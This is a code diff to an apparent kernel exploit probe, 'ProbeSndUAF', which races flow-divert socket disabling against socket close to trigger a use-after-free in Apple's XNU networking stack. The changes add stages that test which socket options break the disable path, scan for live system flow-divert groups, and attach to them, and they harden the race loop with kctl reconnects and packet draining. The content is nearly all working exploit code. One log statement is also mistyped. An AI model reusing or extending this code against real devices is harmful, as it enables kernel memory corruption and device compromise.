@@ -278,10 +278,11 @@ static int snd_send_group_init(int kfd, const char *tag) {
 // Returns: 1 = got CONNECT (*out_conn_be = conn_id network order), 0 = timeout/other.
 static int snd_recv_connect(int kfd, uint32_t *out_conn_be, int timeout_ms,
                             uint8_t *first_bytes, int *out_len, int *out_type,
-                            int *out_discarded) {
+                            int *out_discarded, int *out_poll, int *out_recverr) {
     double t0 = snd_now_s();
     int discarded = 0;
-    for (int tries = 0; tries < 6; tries++) {
+    int last_poll = 0, last_rerr = 0;
+    for (int tries = 0; tries < 8; tries++) {
         int remain = timeout_ms - (int)((snd_now_s() - t0) * 1000.0);
         if (remain < 0) remain = 0;
         struct pollfd pfd;
@@ -289,10 +290,12 @@ static int snd_recv_connect(int kfd, uint32_t *out_conn_be, int timeout_ms,
         pfd.events = POLLIN;
         pfd.revents = 0;
         int pr = poll(&pfd, 1, remain);
+        last_poll = (pr < 0) ? -errno : (pr == 0 ? 0 : (int)pfd.revents | 0x100);
         if (pr <= 0 || !(pfd.revents & POLLIN)) break;
         uint8_t buf[4096];
         errno = 0;
         ssize_t n = recv(kfd, buf, sizeof buf, 0);
+        last_rerr = (n < 0) ? errno : 0;
         if (n < 0) break;
         if (out_type) *out_type = (n > 0) ? buf[0] : -1;
         if (out_len) *out_len = (int)n;
@@ -303,12 +306,28 @@ static int snd_recv_connect(int kfd, uint32_t *out_conn_be, int timeout_ms,
         if (n >= 8 && buf[0] == SND_PKT_CONNECT) {
             memcpy(out_conn_be, buf + 4, 4);
             if (out_discarded) *out_discarded = discarded;
+            if (out_poll) *out_poll = last_poll;
+            if (out_recverr) *out_recverr = last_rerr;
             return 1;
         }
         discarded++;
     }
     if (out_discarded) *out_discarded = discarded;
+    if (out_poll) *out_poll = last_poll;
+    if (out_recverr) *out_recverr = last_rerr;
     return 0;
+}
+
+// Non-blocking drain of any extra kernel->provider packets (CLOSE/DATA/...).
+static int snd_drain_kfd(int kfd) {
+    int n = 0;
+    uint8_t buf[4096];
+    for (int i = 0; i < 32; i++) {
+        ssize_t r = recv(kfd, buf, sizeof buf, MSG_DONTWAIT);
+        if (r < 0) break;
+        n++;
+    }
+    return n;
 }
 
 static int g_snd_ifindex = 0;
@@ -373,8 +392,8 @@ static int snd_find_ifindex(struct sockaddr_in *dst, char *name_out, size_t name
     return ifindex;
 }
 
-static int snd_make_udp(struct sockaddr_in *dst, int use_options, int *out_opt_err,
-                        int *out_sndbuf_err) {
+static int snd_make_udp(struct sockaddr_in *dst, int use_options, int use_boundif,
+                        int *out_opt_err, int *out_sndbuf_err) {
     int u = socket(AF_INET, SOCK_DGRAM, 0);
     if (u < 0) return -1;
     if (out_opt_err) *out_opt_err = 0;
@@ -389,7 +408,7 @@ static int snd_make_udp(struct sockaddr_in *dst, int use_options, int *out_opt_e
             if (out_opt_err) *out_opt_err = errno;
         }
     }
-    if (g_snd_ifindex > 0) {
+    if (use_boundif && g_snd_ifindex > 0) {
         int idx = g_snd_ifindex;
         if (setsockopt(u, IPPROTO_IP, IP_BOUND_IF, &idx, sizeof idx) != 0) {
             if (out_sndbuf_err && *out_sndbuf_err == 0) *out_sndbuf_err = errno;
@@ -402,21 +421,35 @@ static int snd_make_udp(struct sockaddr_in *dst, int use_options, int *out_opt_e
     any.sin_port = 0;
     any.sin_addr.s_addr = htonl(INADDR_ANY);
     (void)bind(u, (struct sockaddr *)&any, sizeof any);
-    if (!g_snd_boundif_logged) {
-        g_snd_boundif_logged = 1;
-        [[ProbeLog shared] log:@"snduaf: mkudp ifindex=%d(%s) ip_options_err=%d sndbuf_or_boundif_err=%d",
-            g_snd_ifindex, g_snd_ifname, out_opt_err ? *out_opt_err : -1,
-            out_sndbuf_err ? *out_sndbuf_err : -1];
-    }
     (void)dst;
     return u;
 }
 
+// Control test: plain UDP socket with IP_OPTIONS/IP_BOUND_IF (no flow-divert).
+static void snd_plain_variant(struct sockaddr_in *dst, const char *tag,
+                              int use_options, int use_boundif) {
+    int opt_err = 0, sb_err = 0;
+    int u = snd_make_udp(dst, use_options, use_boundif, &opt_err, &sb_err);
+    if (u < 0) { [[ProbeLog shared] log:@"snduaf: %s socket fail errno=%d", tag, errno]; return; }
+    uint8_t payload[16];
+    memset(payload, 0x41, sizeof payload);
+    errno = 0;
+    ssize_t sr = sendto(u, payload, 8, 0, (struct sockaddr *)dst, sizeof *dst);
+    int se = errno;
+    int soerr = -1;
+    socklen_t sl = sizeof soerr;
+    (void)getsockopt(u, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+    [[ProbeLog shared] log:@"snduaf: %s plain opts=%d bound=%d opt_err=%d sb_err=%d sendto -> %zd errno=%d(%s) soerr=%d",
+        tag, use_options, use_boundif, opt_err, sb_err, sr, se, strerror(se), soerr];
+    close(u);
+}
+
 // One complete flow-divert disable (no race) to validate every step on this device.
 static void snd_single_shot(int kfd, uint32_t kunit, struct sockaddr_in *dst,
-                            uint32_t token_unit, const char *tag) {
+                            uint32_t token_unit, const char *tag,
+                            int use_options, int use_boundif, size_t plen) {
     int opt_err = 0, sb_err = 0;
-    int u = snd_make_udp(dst, 1, &opt_err, &sb_err);
+    int u = snd_make_udp(dst, use_options, use_boundif, &opt_err, &sb_err);
     if (u < 0) {
         [[ProbeLog shared] log:@"snduaf: %s socket() failed errno=%d", tag, errno];
         return;
@@ -426,25 +459,26 @@ static void snd_single_shot(int kfd, uint32_t kunit, struct sockaddr_in *dst,
     errno = 0;
     int tr = setsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tlen);
     int te = errno;
-    [[ProbeLog shared] log:@"snduaf: %s token unit=%#x -> ret=%d errno=%d(%s) [opt_err=%d sndbuf_err=%d]",
-        tag, token_unit, tr, te, strerror(te), opt_err, sb_err];
+    [[ProbeLog shared] log:@"snduaf: %s opts=%d bound=%d plen=%zu token unit=%#x -> ret=%d errno=%d(%s) [opt_err=%d sb_err=%d]",
+        tag, use_options, use_boundif, plen, token_unit, tr, te, strerror(te), opt_err, sb_err];
     if (tr != 0) { close(u); return; }
 
-    static uint8_t payload[8192];
+    static uint8_t payload[16384];
     memset(payload, 0x41, sizeof payload);
+    if (plen > sizeof payload) plen = sizeof payload;
     errno = 0;
-    ssize_t sr = sendto(u, payload, 8192, 0, (struct sockaddr *)dst, sizeof *dst);
+    ssize_t sr = sendto(u, payload, plen, 0, (struct sockaddr *)dst, sizeof *dst);
     int se = errno;
-    [[ProbeLog shared] log:@"snduaf: %s sendto(8192) -> %zd errno=%d(%s)", tag, sr, se, strerror(se)];
+    [[ProbeLog shared] log:@"snduaf: %s sendto(%zu) -> %zd errno=%d(%s)", tag, plen, sr, se, strerror(se)];
     if (sr <= 0) { close(u); return; }
 
     uint8_t first[16] = {0};
-    int n = -1, type = -1, disc = -1;
+    int n = -1, type = -1, disc = -1, prc = 0, rerr = 0;
     uint32_t conn_be = 0;
-    int got = snd_recv_connect(kfd, &conn_be, 100, first, &n, &type, &disc);
+    int got = snd_recv_connect(kfd, &conn_be, 100, first, &n, &type, &disc, &prc, &rerr);
     uint32_t conn_host = ntohl(conn_be);
-    [[ProbeLog shared] log:@"snduaf: %s recv_connect got=%d n=%d type=%d disc=%d conn_id=%u hdr=%02x%02x%02x%02x %02x%02x%02x%02x",
-        tag, got, n, type, disc, conn_host,
+    [[ProbeLog shared] log:@"snduaf: %s recv_connect got=%d n=%d type=%d disc=%d poll=%d rerr=%d conn_id=%u hdr=%02x%02x%02x%02x %02x%02x%02x%02x",
+        tag, got, n, type, disc, prc, rerr, conn_host,
         first[0], first[1], first[2], first[3], first[4], first[5], first[6], first[7]];
     if (!got) { close(u); return; }
 
@@ -456,12 +490,30 @@ static void snd_single_shot(int kfd, uint32_t kunit, struct sockaddr_in *dst,
     [[ProbeLog shared] log:@"snduaf: %s send(kctl CONNECT_RESULT err=1 len=%zu) -> %zd errno=%d(%s)",
         tag, rlen, kr, ke, strerror(ke)];
 
+    // pending so_error (clears it), and whether the socket is still diverted
+    int soerr = -1;
+    socklen_t sl = sizeof soerr;
+    int ger = getsockopt(u, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+    [[ProbeLog shared] log:@"snduaf: %s SO_ERROR ret=%d soerr=%d(%s)", tag, ger, soerr,
+        (soerr >= 0 && soerr < 200) ? strerror(soerr) : "?"];
+    uint8_t tbuf[160];
+    socklen_t tl = sizeof tbuf;
+    errno = 0;
+    int tgr = getsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tbuf, &tl);
+    int tge = errno;
+    [[ProbeLog shared] log:@"snduaf: %s token_get ret=%d errno=%d(%s) len=%u (ret==0 => still diverted)",
+        tag, tgr, tge, strerror(tge), (unsigned)tl];
+
     // If flow_divert_disable succeeded, so_proto is UDP again and a small sendto works.
     errno = 0;
     ssize_t vr = sendto(u, payload, 5, 0, (struct sockaddr *)dst, sizeof *dst);
     int ve = errno;
     [[ProbeLog shared] log:@"snduaf: %s post-disable sendto(5) -> %zd errno=%d(%s) %s",
         tag, vr, ve, strerror(ve), (vr == 5) ? "(disable OK)" : "(disable may have failed / detached)"];
+    int drained = snd_drain_kfd(kfd);
+    if (drained > 0) {
+        [[ProbeLog shared] log:@"snduaf: %s drained %d extra kctl packets", tag, drained];
+    }
 
     close(u);
 }
@@ -575,10 +627,83 @@ void ProbeSndUAF(void) {
     g_snd_ifindex = snd_find_ifindex(&dst, g_snd_ifname, sizeof g_snd_ifname);
     [[ProbeLog shared] log:@"snduaf: route ifindex=%d name=\"%s\"", g_snd_ifindex, g_snd_ifname];
 
-    // Stage A: full single-shot capability check with small packet
-    snd_single_shot(kfd, kunit, &dst, SND_FD_SENTINEL, "stageA");
-    // If sentinel token failed inside stageA, try token with assigned unit next round only if needed
-    // (stageA logs result; race phase always tries sentinel first, then unit).
+    // Stage A: isolate which socket options break flow_divert_disable
+    snd_plain_variant(&dst, "ctl0", 0, 0);
+    snd_plain_variant(&dst, "ctl1", 1, 0);
+    snd_plain_variant(&dst, "ctl2", 0, 1);
+    snd_plain_variant(&dst, "ctl3", 1, 1);
+    snd_single_shot(kfd, kunit, &dst, SND_FD_SENTINEL, "A0", 0, 0, 1024);
+    snd_single_shot(kfd, kunit, &dst, SND_FD_SENTINEL, "A1", 1, 0, 1024);
+    snd_single_shot(kfd, kunit, &dst, SND_FD_SENTINEL, "A2", 0, 1, 1024);
+    snd_single_shot(kfd, kunit, &dst, SND_FD_SENTINEL, "A3", 1, 1, 8192);
+
+    // Stage B: are any out-of-process flow-divert groups (units 1..30) alive?
+    // token CTL_UNIT=0 + AGGREGATE_UNIT(26)=bit(unit-1): setsockopt succeeds iff
+    // flow_divert_group_lookup(unit, NULL) found g_flow_divert_groups[unit].
+    uint32_t found_units[30];
+    int found_n = 0;
+    for (uint32_t unit = 1; unit < 31; unit++) {
+        int su = socket(AF_INET, SOCK_DGRAM, 0);
+        if (su < 0) break;
+        uint8_t tok[64];
+        size_t tl = 0;
+        uint32_t zero = 0;
+        tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+        uint32_t aggb = htonl(1u << (unit - 1));
+        tl += snd_put_tlv(tok + tl, 26 /* AGGREGATE_UNIT */, &aggb, 4);
+        errno = 0;
+        int r = setsockopt(su, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl);
+        int e = errno;
+        if (r == 0 && found_n < 30) found_units[found_n++] = unit;
+        if (found_n <= 8 && (r == 0 || e != EINVAL)) {
+            [[ProbeLog shared] log:@"snduaf: group scan unit=%u -> ret=%d errno=%d(%s)", unit, r, e, strerror(e)];
+        }
+        close(su);
+    }
+    [[ProbeLog shared] log:@"snduaf: group scan done found=%d first=%d", found_n, found_n ? (int)found_units[0] : 0];
+
+    // Stage C: if a system group exists, attach with CTL_UNIT=0 (policy_control_unit=0)
+    // and see whether its provider replies with an error (which would reach
+    // flow_divert_disable on 27.0.1).
+    if (found_n > 0) {
+        uint32_t g = found_units[0];
+        int opt_err = 0, sb_err = 0;
+        int su = snd_make_udp(&dst, 1, 1, &opt_err, &sb_err);
+        if (su >= 0) {
+            uint8_t tok[64];
+            size_t tl = 0;
+            uint32_t zero = 0;
+            tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+            uint32_t aggb = htonl(1u << (g - 1));
+            tl += snd_put_tlv(tok + tl, 26, &aggb, 4);
+            errno = 0;
+            int r = setsockopt(su, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl);
+            int e = errno;
+            [[ProbeLog shared] log:@"snduaf: C0 group=%u token(set unit0 agg bit) ret=%d errno=%d(%s)", g, r, e, strerror(e)];
+            if (r == 0) {
+                static uint8_t cpay[8192];
+                memset(cpay, 0x43, sizeof cpay);
+                errno = 0;
+                ssize_t cs = sendto(su, cpay, 8192, 0, (struct sockaddr *)&dst, sizeof dst);
+                int ce2 = errno;
+                [[ProbeLog shared] log:@"snduaf: C0 sendto(8192) -> %zd errno=%d(%s)", cs, ce2, strerror(ce2)];
+                usleep(100000);
+                int soerr = -1; socklen_t sl = sizeof soerr;
+                (void)getsockopt(su, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+                uint8_t tb[160]; socklen_t tgl = sizeof tb;
+                errno = 0;
+                int tgr = getsockopt(su, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tb, &tgl);
+                int tge = errno;
+                errno = 0;
+                ssize_t c3 = sendto(su, cpay, 5, 0, (struct sockaddr *)&dst, sizeof dst);
+                int ce3 = errno;
+                [[ProbeLog shared] log:@"snduaf: C0 after 100ms: SO_ERROR=%d token_get ret=%d errno=%d(%s) sendto(5)->%zd errno=%d(%s)",
+                    soerr, tgr, tge, strerror(tge), c3, ce3, strerror(ce3));
+                (void)snd_drain_kfd(kfd);
+            }
+            close(su);
+        }
+    }
 
     // Start closer thread
     atomic_store(&g_closer_req, 0);
@@ -594,7 +719,7 @@ void ProbeSndUAF(void) {
     struct snd_bstat bs[SND_NBUCKET];
     memset(bs, 0, sizeof bs);
     uint64_t rounds = 0, token_fail = 0, recv_fail = 0, badpkt = 0, send_err = 0, close_err = 0;
-    uint64_t early = 0, inside = 0, late = 0, stuck = 0, detail_logs = 0;
+    uint64_t early = 0, inside = 0, late = 0, stuck = 0, detail_logs = 0, drain_total = 0;
     uint64_t cb_all[5] = {0};
     int use_unit_token = 0;
 
@@ -629,7 +754,7 @@ void ProbeSndUAF(void) {
         }
 
         int opt_err = 0, sb_err = 0;
-        int u = snd_make_udp(&dst, use_options, &opt_err, &sb_err);
+        int u = snd_make_udp(&dst, use_options, 1, &opt_err, &sb_err);
         if (u < 0) { token_fail++; continue; }
 
         uint8_t tok[32];
@@ -682,15 +807,29 @@ void ProbeSndUAF(void) {
         (void)sendto(u, payload, plen2, 0, (struct sockaddr *)&dst, sizeof dst);
 
         uint8_t first[16] = {0};
-        int n = -1, type = -1, disc = -1;
+        int n = -1, type = -1, disc = -1, prc = 0, rerr = 0;
         uint32_t conn_be = 0;
-        int got = snd_recv_connect(kfd, &conn_be, 30, first, &n, &type, &disc);
+        int got = snd_recv_connect(kfd, &conn_be, 5, first, &n, &type, &disc, &prc, &rerr);
         if (!got) {
             recv_fail++;
-            if (recv_fail <= 6) {
-                [[ProbeLog shared] log:@"snduaf: recv CONNECT fail n=%d type=%d disc=%d", n, type, disc];
+            if (recv_fail <= 12 || (recv_fail & 63) == 1) {
+                [[ProbeLog shared] log:@"snduaf: recv CONNECT fail n=%d type=%d disc=%d poll=%d rerr=%d round=%llu -> reconnect kctl",
+                    n, type, disc, prc, rerr, rounds];
             }
             close(u);
+            // Drop the kctl group and start a fresh one: a wedged group->send_queue
+            // (CTL_ENQUEUE_BLOCKED) would otherwise silently swallow all CONNECT packets.
+            close(kfd);
+            uint32_t ku2 = 0; int ce2 = 0;
+            kfd = snd_connect_unit(fd_id, SND_FD_SENTINEL, &ku2, &ce2);
+            if (kfd < 0) {
+                [[ProbeLog shared] log:@"snduaf: kctl reconnect FAIL errno=%d(%s) at round=%llu", ce2, strerror(ce2), rounds];
+                break;
+            }
+            kunit = ku2;
+            krounds = 0;
+            use_unit_token = 0;
+            snd_send_group_init(kfd, "reinit");
             continue;
         }
 
@@ -777,15 +916,26 @@ void ProbeSndUAF(void) {
             }
         }
 
+        {
+            int drained = snd_drain_kfd(kfd);
+            if (drained > 0) {
+                drain_total += (uint64_t)drained;
+                if (drain_total <= 8) {
+                    [[ProbeLog shared] log:@"snduaf: drained %d extra kctl packets after round %llu (total=%llu)",
+                        drained, rounds, drain_total];
+                }
+            }
+        }
+
         rounds++;
         krounds++;
 
         double tn = snd_now_s();
         if (tn - t_last_log >= 1.0) {
             t_last_log = tn;
-            [[ProbeLog shared] log:@"snduaf: t=%.0fs rounds=%llu tfail=%llu rfail=%llu bad=%llu serr=%llu cerr=%llu early=%llu inside=%llu late=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
-                tn - t_start, rounds, token_fail, recv_fail, badpkt, send_err, close_err,
-                early, inside, late,
+            [[ProbeLog shared] log:@"snduaf: t=%.0fs rounds=%llu tfail=%llu rfail=%llu serr=%llu cerr=%llu early=%llu inside=%llu late=%llu drain=%llu kctl_unit=%u | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
+                tn - t_start, rounds, token_fail, recv_fail, send_err, close_err,
+                early, inside, late, drain_total, kunit,
                 cb_all[0], cb_all[1], cb_all[2], cb_all[3], cb_all[4]];
         }
     }
@@ -795,8 +945,8 @@ void ProbeSndUAF(void) {
     atomic_fetch_add(&g_closer_req, 1);
     pthread_join(cth, NULL);
 
-    [[ProbeLog shared] log:@"snduaf: done rounds=%llu tfail=%llu rfail=%llu serr=%llu cerr=%llu early=%llu inside=%llu late=%llu stuck=%llu",
-        rounds, token_fail, recv_fail, send_err, close_err, early, inside, late, stuck];
+    [[ProbeLog shared] log:@"snduaf: done rounds=%llu tfail=%llu rfail=%llu serr=%llu cerr=%llu early=%llu inside=%llu late=%llu stuck=%llu drain=%llu",
+        rounds, token_fail, recv_fail, send_err, close_err, early, inside, late, stuck, drain_total];
     for (int i = 0; i < SND_NBUCKET; i++) {
         struct snd_bstat *st = &bs[i];
         if (!st->n) continue;
